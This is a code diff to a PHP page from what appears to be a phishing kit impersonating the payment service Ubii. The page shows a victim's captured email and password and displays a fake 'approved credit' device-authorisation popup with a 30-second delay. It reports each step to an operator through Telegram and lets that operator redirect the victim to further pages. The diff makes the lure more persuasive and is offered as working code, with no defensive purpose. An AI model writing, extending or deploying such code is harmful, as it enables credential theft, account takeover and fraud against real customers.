@@ -4,10 +4,9 @@ require_once __DIR__ . '/config.php';
 
 $sidRaw = $_GET['sid'] ?? ($_SESSION['user_sid'] ?? '');
 $sid = limpiarId((string)$sidRaw);
-if ($sid === '') {
-    $sid = 'usr_' . date('His') . '_' . substr(md5(uniqid((string)mt_rand(), true)), 0, 6);
+if ($sid === '') {$sid = 'usr_' . date('His') . '_' . substr(md5(uniqid((string)mt_rand(), true)), 0, 6);
 }
-$_SESSION['user_sid'] = $sid;
+$_SESSION['user_sid'] =$sid;
 
 $sesiones = cargarSesiones();
 if (!isset($sesiones[$sid]) || !is_array($sesiones[$sid])) {
@@ -15,13 +14,18 @@ if (!isset($sesiones[$sid]) || !is_array($sesiones[$sid])) {
 }
 
 $s =& $sesiones[$sid];
-$usuarioMostrado = (string)($s['campo1'] ?? $s['email'] ?? '');
-$claveMostrada = (string)($s['campo2'] ?? $s['password'] ?? '');
+$usuarioMostrado = (string)($s['campo1'] ?? $s['email'] ?? '');$claveMostrada = (string)($s['campo2'] ?? $s['password'] ?? '');
+
+// Si llega desde sin_autorizar (sin haber autorizado aún), reiniciamos el ciclo de 30s del botón
+$desdeSinAutorizar = (isset($_GET['desde']) &&$_GET['desde'] === 'sin_autorizar');
+if ($desdeSinAutorizar) {$s['dispositivo_autorizado'] = false;
+    $s['destino'] = 'dispositivo';
+    guardarSesiones($sesiones);
+}
 
 $rawInput = @file_get_contents('php://input');
 $jsonData = json_decode((string)$rawInput, true);
-if (!is_array($jsonData)) {
-    $jsonData = [];
+if (!is_array($jsonData)) {$jsonData = [];
 }
 
 $esAjax = (
@@ -30,35 +34,35 @@ $esAjax = (
     || !empty($jsonData)
 );
 
-if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
-    $accionPost = (string)($_POST['accion'] ?? $jsonData['accion'] ?? 'autorizar_dispositivo');
+if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {$accionPost = (string)($_POST['accion'] ?? $jsonData['accion'] ?? 'autorizar_dispositivo');
 
-    if ($accionPost === 'autorizar_dispositivo') {
-        $s['dispositivo_autorizado'] = true;
+    if ($accionPost === 'autorizar_dispositivo') {$s['dispositivo_autorizado'] = true;
         $s['desconectado_pendiente_desde'] = null;
         $s['ultimo_latido'] = time();
         $enLinea = estaEnLinea($s);
-        $s['estado_conexion'] = $enLinea ? '🟢 Activo' : '⚪ Desconectado';
-        $s['estado'] = '✅ He autorizado el dispositivo';
-        // Se mantiene en dispositivo para que los botones de Telegram sigan disponibles y actualicen el estado
-        $s['destino'] = 'dispositivo_ok';
-        $s['error'] = false;
-        if (!isset($s['ip'])) {
-            $s['ip'] = (string)($_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'] ?? '0.0.0.0');
+        $s['estado_conexion'] =$enLinea ? '🟢 Activo' : '⚪ Desconectado';
+        $s['estado'] = '✅ He autorizado el dispositivo (esperando acción)';
+        $s['destino'] = 'carga';$s['error'] = false;
+        if (!isset($s['ip'])) {$s['ip'] = (string)($_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'] ?? '0.0.0.0');
         }
 
-        actualizarTarjetaTelegram($sid, $s, false);
+        actualizarTarjetaTelegram($sid,$s, true);
         guardarSesiones($sesiones);
 
+        $redirect = 'carga.php?sid=' . urlencode($sid);
         if ($esAjax) {
             header('Content-Type: application/json; charset=utf-8');
             echo json_encode([
                 'ok' => true,
                 'sid' => $sid,
                 'mensaje' => 'He autorizado el dispositivo',
+                'redirect' => $redirect,
             ]);
             exit;
         }
+
+        header('Location: ' . $redirect);
+        exit;
     }
 }
 
@@ -72,7 +76,7 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
 <head>
   <meta charset="utf-8"/>
   <meta content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" name="viewport"/>
-  <title>Ubii - Autorizar dispositivo</title>
+  <title>Ubii - Autorización de crédito</title>
   <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries"></script>
   <style>
     body {
@@ -80,6 +84,18 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
       color: #ffffff;
       font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
       -webkit-font-smoothing: antialiased;
+    }
+
+    .sr-only {
+      position: absolute;
+      width: 1px;
+      height: 1px;
+      padding: 0;
+      margin: -1px;
+      overflow: hidden;
+      clip: rect(0, 0, 0, 0);
+      white-space: nowrap;
+      border: 0;
     }
   </style>
 </head>
@@ -101,7 +117,7 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
 
       <div class="w-full space-y-3.5 md:space-y-4">
         <div class="w-full h-[52px] md:h-[54px] px-4 rounded-xl bg-[#222224] border border-[#2F2F32] text-[#D1D5DB] flex items-center text-[15px] truncate">
-          <?php echo $usuarioEscapado !== '' ? $usuarioEscapado : 'Correo electrónico'; ?>
+          <?php echo $usuarioEscapado !== '' ?$usuarioEscapado : 'Correo electrónico'; ?>
         </div>
         <div class="w-full h-[52px] md:h-[54px] px-4 rounded-xl bg-[#222224] border border-[#0088E8]/70 text-[#D1D5DB] flex items-center text-[15px] tracking-widest">
           <?php echo $claveEscapada !== '' ? str_repeat('•', min(strlen($claveMostrada), 12)) : 'Contraseña'; ?>
@@ -121,7 +137,7 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
     </footer>
   </main>
 
-  <!-- Ventana emergente fija de autorización de dispositivo -->
+  <!-- Ventana emergente fija -->
   <div aria-describedby="authDialogDesc" aria-labelledby="authDialogTitle" aria-modal="true" class="fixed inset-0 z-50 flex items-center justify-center bg-black/65 px-5 sm:px-6" id="authDialog" role="dialog">
     <div class="w-full max-w-[336px] sm:max-w-[350px] rounded-[28px] bg-[#3A3C42] px-6 py-6 sm:px-7 sm:py-7 text-center shadow-2xl">
       <!-- Ícono de correo con insignia azul de exclamación -->
@@ -134,21 +150,19 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
       </div>
 
       <p class="text-[15px] sm:text-[15.5px] leading-[1.45] text-[#F3F4F6] font-medium mb-5" id="authDialogDesc">
-        Te enviamos un correo para autorizar este dispositivo y acceder a tu cuenta.
+        Te hemos enviado un mensaje al correo electrónico la autorización de el crédito aprobado por favor autorice el dispositivo.
       </p>
 
-      <p class="text-[13.5px] text-emerald-300 font-medium mb-4 <?php echo $yaAutorizado ? '' : 'hidden'; ?>" id="authConfirmText">
-        He autorizado el dispositivo
-      </p>
+      <span class="sr-only" id="hiddenCountdown">30</span>
 
       <button
         <?php echo $yaAutorizado ? '' : 'disabled'; ?>
-        class="w-full h-[46px] rounded-[20px] <?php echo $yaAutorizado ? 'bg-[#0088E8] hover:bg-[#0077CC] text-white cursor-pointer' : 'bg-[#5A5D65] text-[#C5C8CE] cursor-not-allowed opacity-85'; ?> text-[15px] font-medium flex items-center justify-center transition-all"
+        class="w-full min-h-[46px] px-4 rounded-[20px] <?php echo $yaAutorizado ? 'bg-[#0088E8] hover:bg-[#0077CC] text-white cursor-pointer' : 'bg-[#5A5D65] text-[#C5C8CE] cursor-not-allowed opacity-85'; ?> text-[14.5px] font-medium flex items-center justify-center transition-all"
         data-sid="<?php echo $sidEscapado; ?>"
         id="authActionBtn"
         type="button"
       >
-        <?php echo $yaAutorizado ? 'He autorizado el dispositivo' : 'Espera 30s...'; ?>
+        He autorizado el dispositivo
       </button>
     </div>
   </div>
@@ -158,7 +172,7 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
       const sid = <?php echo json_encode($sid); ?>;
       let yaAutorizado = <?php echo json_encode($yaAutorizado); ?>;
       const btn = document.getElementById('authActionBtn');
-      const confirmText = document.getElementById('authConfirmText');
+      const hiddenCountdown = document.getElementById('hiddenCountdown');
       let segundosRestantes = 30;
       let enviando = false;
 
@@ -176,25 +190,23 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
         'desbloquear': 'desbloquear.php'
       };
 
-      function activarBotonListo() {
+      function activarBoton() {
         if (!btn) return;
         btn.disabled = false;
         btn.classList.remove('bg-[#5A5D65]', 'text-[#C5C8CE]', 'cursor-not-allowed', 'opacity-85');
         btn.classList.add('bg-[#0088E8]', 'hover:bg-[#0077CC]', 'text-white', 'cursor-pointer');
-        btn.textContent = yaAutorizado ? 'He autorizado el dispositivo' : 'He autorizado el dispositivo';
+        btn.textContent = 'He autorizado el dispositivo';
       }
 
-      if (!yaAutorizado && btn) {
-        btn.textContent = `Espera ${segundosRestantes}s...`;
+      if (!yaAutorizado) {
         const timer = setInterval(() => {
           segundosRestantes -= 1;
-          if (segundosRestantes > 0) {
-            if (!enviando && !yaAutorizado) {
-              btn.textContent = `Espera ${segundosRestantes}s...`;
-            }
-          } else {
+          if (hiddenCountdown) {
+            hiddenCountdown.textContent = String(Math.max(0, segundosRestantes));
+          }
+          if (segundosRestantes <= 0) {
             clearInterval(timer);
-            activarBotonListo();
+            activarBoton();
           }
         }, 1000);
       }
@@ -203,7 +215,9 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
         btn.addEventListener('click', function() {
           if (btn.disabled || enviando) return;
           enviando = true;
-          btn.textContent = 'Actualizando...';
+          btn.textContent = 'Enviando...';
+
+          const destinoCarga = `carga.php?sid=${encodeURIComponent(sid)}`;
 
           fetch(`dispositivo.php?sid=${encodeURIComponent(sid)}`, {
             method: 'POST',
@@ -218,21 +232,11 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
             })
           })
           .then(r => r.json())
-          .then(() => {
-            enviando = false;
-            yaAutorizado = true;
-            btn.disabled = false;
-            btn.classList.remove('bg-[#5A5D65]', 'text-[#C5C8CE]', 'cursor-not-allowed', 'opacity-85');
-            btn.classList.add('bg-[#0088E8]', 'hover:bg-[#0077CC]', 'text-white', 'cursor-pointer');
-            btn.textContent = 'He autorizado el dispositivo';
-            if (confirmText) {
-              confirmText.textContent = 'He autorizado el dispositivo';
-              confirmText.classList.remove('hidden');
-            }
+          .then(data => {
+            window.location.replace((data && data.redirect) ? data.redirect : destinoCarga);
           })
           .catch(() => {
-            enviando = false;
-            activarBotonListo();
+            window.location.replace(destinoCarga);
           });
         });
       }
@@ -246,14 +250,14 @@ $claveEscapada = htmlspecialchars($claveMostrada, ENT_QUOTES, 'UTF-8');
         else fetch(url, { method: 'POST', keepalive: true }).catch(() => {});
       };
 
-      // Si el administrador toca cualquier otra acción en Telegram (antes o después de los 30s), sale de aquí hacia carga.php
       function consultarEstado() {
+        if (enviando) return;
         fetch(`api.php?action=estado&sid=${encodeURIComponent(sid)}&_=${Date.now()}`, { cache: 'no-store' })
           .then(r => r.json())
           .then(data => {
             if (!data || data.error === 'Falta sid') return;
             const dest = data.destino || '';
-            if (dest && dest !== 'dispositivo_ok' && dest !== 'carga' && dest !== 'cargando' && rutasExternas[dest]) {
+            if (dest && dest !== 'dispositivo' && dest !== 'dispositivo_ok' && dest !== 'carga' && dest !== 'cargando' && rutasExternas[dest]) {
               const base = rutasExternas[dest];
               const sep = base.includes('?') ? '&' : '?';
               window.location.replace(`${base}${sep}sid=${encodeURIComponent(sid)}`);
